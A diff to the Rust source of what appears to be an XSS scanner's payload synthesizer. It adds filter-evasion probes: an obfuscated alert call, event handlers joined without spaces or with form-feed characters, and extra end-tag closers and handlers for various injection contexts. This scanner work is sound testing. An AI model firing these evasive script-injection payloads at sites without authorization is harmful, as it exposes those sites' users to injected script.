@@ -28,13 +28,13 @@ use crate::parameter_analysis::{DelimiterType, InjectionContext};
 /// Upper bound on synthesized payloads returned for a single (context, filter)
 /// pair. Synthesis is meant to be a compact set that runs *before* the full
 /// catalog, so this stays well under the catalog size.
-const MAX_SYNTHESIZED: usize = 48;
+const MAX_SYNTHESIZED: usize = 64;
 
 /// JavaScript execution primitives, highest-preference first. Gating happens
 /// later via [`FilterProfile::allows_str`], so e.g. the backtick form survives a
 /// filter that strips `(` / `)` while the paren forms are dropped, and the
-/// `confirm`/`print` alternates survive a denylist on the literal `alert`.
-const JS_FUNCS: &[&str] = &["alert(1)", "alert`1`", "confirm(1)"];
+/// third one survives a denylist on the names of the dialogs.
+pub(crate) const JS_FUNCS: &[&str] = &["alert(1)", "alert`1`", "self[`al`+`ert`](1)", "confirm(1)"];
 
 /// A call for a filter that takes both parentheses and backticks, in script
 /// code: the thrown error reaches the handler the statement has just set.
@@ -43,7 +43,7 @@ const JS_THROW: &str = "throw onerror=alert,1";
 /// `alert(1)` as character references: an attribute value is decoded before it
 /// runs, so this gets past a filter on parentheses, and past one that changes
 /// letters (`ALERT(1)` calls nothing).
-const REFERENCE_CALL: &str = "&#97;&#108;&#101;&#114;&#116;&#40;&#49;&#41;";
+pub(crate) const REFERENCE_CALL: &str = "&#97;&#108;&#101;&#114;&#116;&#40;&#49;&#41;";
 
 /// Leading-window ("positional") filter bypass — see [`positional_pad_payloads`].
 ///
@@ -296,6 +296,10 @@ const ATTR_UNQUOTED_TEMPLATES: &[&str] = &[
     //    `partial-encode`/`multireflect` fixtures). Needs no angles.
     "x/onmouseover=\"{JS}\"/id=\"{ID}\"/",
     "x accesskey=x onclick={JS} class={CLASS} ",
+    // 3. No white space in front of the handler, for a filter on `\son\w+=`.
+    "x id=\"{ID}\"onfocus={JS} autofocus tabindex=0 ",
+    // 4. The white space that a filter for spaces, tabs and line breaks forgets.
+    "x\x0confocus={JS}\x0cautofocus\x0ctabindex=0\x0cid={ID}\x0c",
 ];
 
 /// URL-bearing attribute value (`href` / `src` / …): the protocol itself
@@ -609,7 +613,7 @@ pub(crate) fn constrained_payloads(
     if case_folded || profile.no_call() {
         // One payload for every element whose content is text to the parser: an
         // end tag without its start tag is ignored.
-        const CLOSERS: &str = "</title></textarea></stYle></noscript></scRipt>";
+        const CLOSERS: &str = "</title></textarea></stYle></noscript></xmp></scRipt>";
         let svg = format!("<svg onload={REFERENCE_CALL} class={{CLASS}}>");
         match context {
             Ctx::Html(Some(DelimiterType::Comment)) => out.push(format!("-->{svg}")),
@@ -643,7 +647,11 @@ pub(crate) fn constrained_payloads(
         match context {
             Ctx::Html(Some(DelimiterType::Comment)) => out.push(format!("-->{SVG}")),
             Ctx::Html(_) => {
-                out.extend(["", "</title>", "</textarea>"].map(|closer| format!("{closer}{SVG}")))
+                let closers = ["title", "textarea", "xmp", "script", "noscript"];
+                out.push(SVG.to_string());
+                out.extend(closers.map(|name| format!("</{name}>{SVG}")));
+                // One less, for a limit of 20.
+                out.push("<svg onload=alert()>".to_string());
             }
             Ctx::Css(_) => out.push(format!("</stYle>{SVG}")),
             // The cut also hides whether another copy of the value is easier.
@@ -655,6 +663,7 @@ pub(crate) fn constrained_payloads(
                 let handler = |name: &str| format!("x{quote} {name}={quote}alert(1)");
                 out.extend([
                     format!("{quote}>{SVG}"),
+                    handler("onclick"),
                     handler("onerror"),
                     handler("onmouseover"),
                 ]);
@@ -696,26 +705,34 @@ pub(crate) fn context_closer(
 /// Payloads for a value in an element whose content never runs; `closer` ends it.
 pub(crate) fn inert_closer_payloads(closer: &str) -> Vec<String> {
     [
-        "<svg onload=alert(1) class={CLASS}>",
-        "<img src=x onerror=alert`1` class={CLASS}>",
+        ("svg onload", JS_FUNCS[0]),
+        ("img src=x onerror", JS_FUNCS[1]),
+        ("svg onload", JS_FUNCS[2]),
     ]
     .iter()
-    .map(|tag| crate::scanning::markers::fill_markers(&format!("{closer}{tag}")))
+    .map(|(tag, call)| format!("{closer}<{tag}={call} class={{CLASS}}>"))
+    .map(|payload| crate::scanning::markers::fill_markers(&payload))
     .collect()
 }
 
-/// Payloads for `tag`, an element that the filter lets through as it is.
+/// Payloads for `tag`, an element that the filter lets through as it is. `closer` ends
+/// the element that the value is in, if nothing in there runs. A filter that looks at
+/// the first `<` only has lost interest by then.
 ///
 /// The tag stays open: after a `<select>`, which gives what is in it no events,
 /// the browser opens a `<b>` or `<a>` that nobody closed again.
-pub(crate) fn allowed_tag_payloads(tag: &str) -> Vec<String> {
+pub(crate) fn allowed_tag_payloads(tag: &str, closer: &str) -> Vec<String> {
+    let lead = match closer {
+        "" => String::new(),
+        _ => format!("<{tag}>{closer}"),
+    };
     [
         "style=content-visibility:auto oncontentvisibilityautostatechange=alert(1) class={CLASS}",
         "onmouseover=alert(1) class={CLASS}",
         "onmouseover=\"alert`1`\" id=\"{ID}\"",
     ]
     .iter()
-    .map(|attrs| crate::scanning::markers::fill_markers(&format!("<{tag} {attrs}>x")))
+    .map(|attrs| crate::scanning::markers::fill_markers(&format!("{lead}<{tag} {attrs}>x")))
     .collect()
 }
 
